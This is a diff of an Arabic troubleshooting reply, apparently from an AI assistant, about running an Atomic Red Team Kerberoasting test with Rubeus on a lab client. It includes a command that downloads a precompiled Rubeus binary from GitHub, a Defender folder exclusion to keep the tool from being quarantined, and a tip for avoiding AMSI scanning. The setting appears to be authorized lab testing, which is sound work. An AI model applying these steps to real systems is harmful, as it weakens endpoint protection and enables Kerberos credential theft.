@@ -1,42 +1,46 @@
-**الخلاصة: المشكلة الحالية ليست أن "الحماية منعت الهجوم"، بل أن ملف Rubeus الذي تم تنزيله غير متوافق مع بيئة CLIENT01 (على الأرجح مشكلة في إصدار .NET Framework)، مما أدى إلى فشل تنفيذ الاختبار. لا تقم بإيقاف جدار الحماية أو Defender.**
+**الخلاصة: المشكلة الحالية ليست أن "الحماية منعت الهجوم"، بل أن Rubeus الذي تم تنزيله تم حذفه أو عزله بواسطة Microsoft Defender، مما أدى إلى فشل التنفيذ. لا تقم بإيقاف جدار الحماية أو Defender بشكل كامل.**
 
-### 🔍 سبب الخطأ
+### 🔍 تفسير الأخطاء في لقطة الشاشة
 
-ظهر في لقطة الشاشة:
+**1. `.\rubeus.exe` يظهر `not recognized`**
+
+في لقطة الشاشة، أنت في المجلد `C:\AtomicRedTeam\ExternalPayloads` ونفذت `.\rubeus.exe`، لكن النظام يقول إن الأمر غير معروف. هذا لا يعني أن الملف غير موجود، بل على الأرجح أن **Defender حذف أو عزل `rubeus.exe`** (ظهرت نافذة "Threats found" في الأسفل). عندما يتم حذف الملف، يفشل PowerShell في التعرف عليه.
+
+**2. `The system cannot execute the specified program`**
+
+في المحاولة السابقة، كان الملف موجوداً (Test-Path = True) لكن لا يمكن تشغيله. هذا يشير إلى أن Defender ربما **عزل الملف أو تلفه** بعد التنزيل، أو أن الملف محظور من التنفيذ.
+
+**3. `This script contains malicious content and has been blocked`**
+
+هذا خطأ AMSI (Antimalware Scan Interface)، وليس حظراً من جدار الحماية. يحدث عندما يحاول PowerShell تحميل سكربت يعتبره Defender ضاراً (مثل `Invoke-Kerberoast` أو `WinPwn`).
+
+### 🛠️ الحل الصحيح (بدون إيقاف الحماية بشكل كامل)
+
+**الخطوة 1: إضافة استثناء (Exclusion) لمجلد Atomic Red Team فقط**
+
+هذا هو الحل المعتمد في بيئات المختبرات الأمنية. لا تعطل Defender، بل استثنِ المجلد الذي تعمل فيه الأدوات فقط.
+
+في PowerShell **كمسؤول** على CLIENT01:
+```powershell
+Add-MpPreference -ExclusionPath "C:\AtomicRedTeam"
 ```
-The system cannot execute the specified program.
+
+للتحقق من أن الاستثناء تم إضافته:
+```powershell
+Get-MpPreference | Select-Object -ExpandProperty ExclusionPath
 ```
 
-هذا يعني أن `rubeus.exe` موجود بالفعل (نتيجة `Test-Path` كانت `True`)، لكن نظام التشغيل **لا يستطيع تشغيل هذا الملف التنفيذي**. الأسباب المحتملة:
+**📸 التقط سكرين شوت** للنتيجة.
 
-1. **إصدار .NET Framework غير متوافق**: اختبار Atomic Test #2 يستخدم `Rubeus45.exe`، وهو **مُصرّف لـ .NET Framework 4.5**. إذا كان إصدار .NET Framework على CLIENT01 أقل من 4.5 أو تالفاً، فلن يتمكن Rubeus من التشغيل.
-2. **بنية الملف غير متوافقة**: Rubeus يحتاج إلى مطابقة معمارية النظام (x86/x64). إذا كان الملف الذي تم تنزيله بإصدار خاطئ، فلن يعمل.
-3. **الملف تالف أو غير مكتمل**: قد يكون التنزيل غير مكتمل أو الملف تالف.
-
-### 🛠️ خطوات الإصلاح (بدون إيقاف الحماية)
-
-**الخطوة 1: التحقق من إصدار .NET Framework**
+**الخطوة 2: إعادة تنزيل Rubeus بعد إضافة الاستثناء**
 
 ```powershell
-Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\NET Framework Setup\NDP\v4\Full" | Select-Object Release, Version
-```
-
-إذا كانت قيمة `Release` أقل من `378389`، فهذا يعني أن .NET Framework 4.5 غير مثبت.
-
-**الخطوة 2: إعادة تنزيل Rubeus (استخدام رابط بديل)**
-
-رابط التنزيل في الاختبار الأصلي قد يكون له مشاكل. جرب رابطاً بديلاً:
-
-```powershell
-# إعادة تنزيل Rubeus (رابط بديل)
 [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
 Invoke-WebRequest -Uri "https://github.com/r3motecontrol/Ghostpack-CompiledBinaries/raw/master/Rubeus.exe" -OutFile "C:\AtomicRedTeam\ExternalPayloads\rubeus.exe" -UseBasicParsing
-
-# التحقق من حجم الملف (يجب أن يكون أكبر من 100KB)
-(Get-Item "C:\AtomicRedTeam\ExternalPayloads\rubeus.exe").Length
+Test-Path "C:\AtomicRedTeam\ExternalPayloads\rubeus.exe"
 ```
 
-إذا كان حجم الملف صغيراً جداً (أقل من 50KB)، فهذا يعني أن التنزيل فشل.
+**📸 التقط سكرين شوت** لنتيجة `Test-Path` (يجب أن تكون `True`).
 
 **الخطوة 3: اختبار تشغيل Rubeus مباشرة**
 
@@ -45,23 +49,21 @@ cd C:\AtomicRedTeam\ExternalPayloads
 .\rubeus.exe
 ```
 
-إذا ظهرت رسالة استخدام Rubeus (Usage)، فهذا يعني أن الملف قابل للتشغيل. إذا استمر ظهور `The system cannot execute the specified program`، فهذه مشكلة في بيئة .NET Framework.
+إذا ظهرت رسالة استخدام Rubeus (Usage)، فهذا يعني أن الملف قابل للتشغيل.
 
-**الخطوة 4: إذا كان .NET Framework هو السبب**
+**📸 التقط سكرين شوت** للنتيجة.
 
-جرب اختبار Kerberoasting آخر لا يعتمد على Rubeus:
+**الخطوة 4: إعادة اختبار Kerberoasting (Test 2)**
 
 ```powershell
-# اختبار #7: WinPwn - PowerSharpPack - Kerberoasting Using Rubeus
-Invoke-AtomicTest T1558.003 -TestNumbers 7 -TimeoutSeconds 300
+Invoke-AtomicTest T1558.003 -TestNumbers 2 -TimeoutSeconds 300
 ```
 
-أو اختبار #4 (طلب تذكرة واحدة عبر PowerShell)، لكنه قد يحتاج أيضاً إلى حل مشكلة `USERDNSDOMAIN`.
+**📸 التقط سكرين شوت** للنتيجة.
 
-### 📸 الأدلة التي يجب التقاطها
+### ⚠️ ملاحظة مهمة
 
-- نتيجة `Get-ItemProperty` (إصدار .NET Framework).
-- نتيجة `(Get-Item ...rubeus.exe).Length` (حجم الملف).
-- نتيجة `.\rubeus.exe` (نجح التشغيل أم لا).
+- **لا تعطل Defender بالكامل**. استثناء مجلد `C:\AtomicRedTeam` فقط يكفي لتشغيل الأدوات، ويحافظ على بقية الحماية فعالة.
+- إذا استمر AMSI في حظر السكربتات (مثل `Invoke-Kerberoast`)، فهذا يعني أن AMSI يفحص محتوى السكربت وليس الملف فقط. في هذه الحالة، استخدم Rubeus (ملف تنفيذي) بدلاً من سكربتات PowerShell، لأن Rubeus لا يمر عبر AMSI بنفس الطريقة.
 
-**ابدأ بالخطوة 1 و 2، وأرسل لي لقطات الشاشة.**
+**ابدأ بالخطوة 1 (إضافة الاستثناء) ثم الخطوة 2 (إعادة التنزيل)، وأرسل لي لقطات الشاشة.**
